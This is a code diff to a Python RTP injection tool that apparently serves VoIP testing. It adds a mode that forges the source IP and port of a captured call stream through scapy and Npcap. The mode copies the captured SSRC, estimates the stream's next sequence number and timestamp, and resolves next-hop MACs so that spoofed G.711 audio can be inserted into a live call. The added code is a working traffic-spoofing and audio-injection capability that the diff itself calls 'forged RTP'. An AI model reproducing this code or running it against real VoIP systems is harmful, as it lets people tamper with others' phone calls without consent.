@@ -123,6 +123,17 @@ class RtpSendResult:
     sent: list[tuple[float, str, str, int, int, bytes]] = field(default_factory=list)
 
 
+def _continued_rtp_position(reference: RtpPacket, now: float,
+                            interval: float) -> tuple[int, int]:
+    """Estimate the next RTP position from a timestamped captured packet."""
+    if reference.arrived_at <= 0 or interval <= 0:
+        raise ValueError("A timestamped RTP packet and positive interval are required")
+    elapsed = max(0.0, now - reference.arrived_at)
+    steps = max(1, round(elapsed / interval))
+    return ((reference.sequence + steps) & 0xFFFF,
+            (reference.timestamp + 160 * steps) & 0xFFFFFFFF)
+
+
 # ---------------------------------------------------------------------------
 # Transport
 # ---------------------------------------------------------------------------
@@ -1111,11 +1122,18 @@ def inject_rtp(*, host: str, port: int, wav_path: str | None = None,
                ssrc: int | None = None, sequence: int = 0,
                timestamp: int = 0, realtime: bool = True,
                interval: float = 0.02,
+               spoof_source: tuple[str, int] | None = None,
+               spoof_reference: RtpPacket | None = None,
+               inject_iface: str | None = None,
                dry_run: bool = False) -> RtpSendResult:
     """Send RTP frames to ``host:port`` from WAV, tone, DTMF or a capture.
 
     The packet source can be combined: replay stream first, then DTMF, then a
     WAV or a generated tone.  A missing source fills the time with silence.
+    With ``spoof_source`` and ``spoof_reference``, submit packets through Npcap
+    with the captured source tuple and an estimated RTP position. By default
+    this uses the local loopback; ``inject_iface`` selects a routed network
+    adapter. This does not replace the original stream or confirm playback.
     """
     frames: list[tuple[int, bytes, bool]] = []
     sources: list[str] = []
@@ -1156,6 +1174,20 @@ def inject_rtp(*, host: str, port: int, wav_path: str | None = None,
         raise ValueError(
             "No RTP source. Use --wav, --tone, --dtmf, --stream or --silence."
         )
+    if (spoof_source is None) != (spoof_reference is None):
+        raise ValueError("Spoofed RTP requires both source endpoint and reference packet")
+    if inject_iface is not None and spoof_source is None:
+        raise ValueError("A selected Npcap interface requires a spoofed RTP source")
+    if spoof_reference is not None:
+        frames = [frame for frame in frames
+                  if frame[0] == spoof_reference.payload_type]
+        if not frames or any(len(payload) != 160 for _pt, payload, _marker
+                             in frames):
+            raise ValueError("Spoofed RTP requires 20 ms G.711 audio frames "
+                             "matching the captured payload type")
+        sequence, timestamp = _continued_rtp_position(
+            spoof_reference, time.time(), interval)
+        ssrc = spoof_reference.ssrc
     if ssrc is None:
         ssrc = secrets.randbits(32) or 0x53495058
     ssrc &= 0xFFFFFFFF
@@ -1179,14 +1211,70 @@ def inject_rtp(*, host: str, port: int, wav_path: str | None = None,
             note="dry-run" + (" (loop)" if loop and duration is None else ""),
         )
 
-    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sender = None
     try:
-        sock.connect((host, port))
-        local_ip, local_port = sock.getsockname()
-        peer_ip = sock.getpeername()[0]
-    except OSError:
-        sock.close()
+        if spoof_source is not None:
+            from scapy.all import (Ether, IP, UDP, Raw, conf, get_if_hwaddr,
+                                   getmacbyip, resolve_iface)
+            from scapy.data import DLT_EN10MB, DLT_NULL, DLT_RAW, DLT_RAW_ALT
+            from scapy.layers.l2 import Loopback
+
+            local_ip, local_port = spoof_source
+            peer_ip = host
+            if inject_iface is None:
+                sender = conf.L2socket(iface=r"\Device\NPF_Loopback")
+                link_layer = lambda ip_packet: Loopback() / ip_packet
+            else:
+                selected = resolve_iface(inject_iface)
+                adapter = selected.network_name
+                routed = conf.route.route(peer_ip)[0]
+                if routed != adapter:
+                    raise ValueError(
+                        f"Destination {peer_ip} routes through {routed}, "
+                        f"not the selected Npcap interface {adapter}.")
+                sender = conf.L2socket(iface=adapter)
+                datalink = sender.pcap_fd.datalink()
+                if datalink == DLT_EN10MB:
+                    # The route check keeps getmacbyip's ARP on this adapter.
+                    destination_mac = getmacbyip(peer_ip)
+                    if not destination_mac:
+                        raise ValueError(
+                            f"Could not resolve the next-hop MAC for {peer_ip} "
+                            f"on {selected.name}.")
+                    source_mac = get_if_hwaddr(adapter)
+                    link_layer = lambda ip_packet: (Ether(src=source_mac,
+                                                          dst=destination_mac)
+                                                     / ip_packet)
+                elif datalink in (DLT_RAW, DLT_RAW_ALT):
+                    link_layer = lambda ip_packet: ip_packet
+                elif datalink == DLT_NULL:
+                    link_layer = lambda ip_packet: Loopback() / ip_packet
+                else:
+                    raise ValueError(
+                        f"Npcap datalink type {datalink} on {selected.name} "
+                        "is not supported for RTP injection.")
+
+            def send_packet(packet: bytes) -> None:
+                ip_packet = (IP(src=local_ip, dst=peer_ip)
+                             / UDP(sport=local_port, dport=port)
+                             / Raw(load=packet))
+                sender.send(link_layer(ip_packet))
+        else:
+            sender = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sender.connect((host, port))
+            local_ip, local_port = sender.getsockname()
+            peer_ip = sender.getpeername()[0]
+
+            def send_packet(packet: bytes) -> None:
+                sender.send(packet)
+    except Exception:
+        if sender is not None:
+            sender.close()
         raise
+    if spoof_reference is not None:
+        # Account for the time spent opening Npcap before the first send.
+        sequence, timestamp = _continued_rtp_position(
+            spoof_reference, time.time(), interval)
     sent: list[tuple[float, str, str, int, int, bytes]] = []
     packets = 0
     payload_bytes = 0
@@ -1207,7 +1295,7 @@ def inject_rtp(*, host: str, port: int, wav_path: str | None = None,
             packet_type, payload, marker = frames[index]
             packet = build_rtp_packet(packet_type, sequence, timestamp, ssrc,
                                        payload, marker=marker)
-            sock.send(packet)
+            send_packet(packet)
             sent.append((time.time(), local_ip, peer_ip, local_port, port,
                          packet))
             packets += 1
@@ -1225,7 +1313,7 @@ def inject_rtp(*, host: str, port: int, wav_path: str | None = None,
     except KeyboardInterrupt:
         interrupted = True
     finally:
-        sock.close()
+        sender.close()
 
     note = ""
     if interrupted:
@@ -1233,6 +1321,10 @@ def inject_rtp(*, host: str, port: int, wav_path: str | None = None,
     elif not loop and index >= len(frames) and (
             duration is None or (time.monotonic() - started) < duration - interval):
         note = "source exhausted"
+    if spoof_source is not None:
+        path = "network interface" if inject_iface else "loopback"
+        note = (note + "; " if note else "") + (
+            f"Npcap {path} submitted forged RTP; delivery/playback unverified")
     return RtpSendResult(
         target=target, source=source_text, packets=packets,
         payload_bytes=payload_bytes, duration=round(time.monotonic() - started, 3),
